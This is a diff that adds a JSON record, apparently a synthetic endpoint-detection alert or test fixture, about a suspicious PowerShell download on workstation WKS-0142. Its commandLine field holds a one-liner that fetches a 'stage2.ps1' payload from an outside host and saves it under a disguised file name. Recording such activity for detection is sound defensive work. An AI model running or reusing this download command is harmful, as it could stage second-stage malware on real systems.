@@ -1,0 +1,14 @@
+{
+  "title": "Suspicious PowerShell download",
+  "severity": "High",
+  "detectedAt": "2026-12-18T10:22:31.004Z",
+  "alertId": "7c9e6679-7425-40de-944b-e07fc1f90ae7",
+  "host": {"name": "WKS-0142", "ip": "10.20.30.40", "mac": "00:15:5d:01:ca:05", "ipv6": "fe80::215:5dff:fe01:ca05"},
+  "process": {
+    "commandLine": "powershell -c \"iwr http://cdn.update-check.xyz/stage2.ps1 -OutFile C:\\Temp\\setup.zip\"",
+    "sha1": "2FD4E1C67A2D28FCED849EE1BB76E7391B93EB12",
+    "sha256": "d7a8fbb307d7809469ca9abcb0082e4f8d5651e46d3cdb762d02d0bf37c9e592"
+  },
+  "sessionId": "9e107d9d372bb6826bd81d3542a419d6",
+  "remote": ["192.0.2.146:443", "[2001:db8:85a3::8a2e:370:7334]:443"]
+}
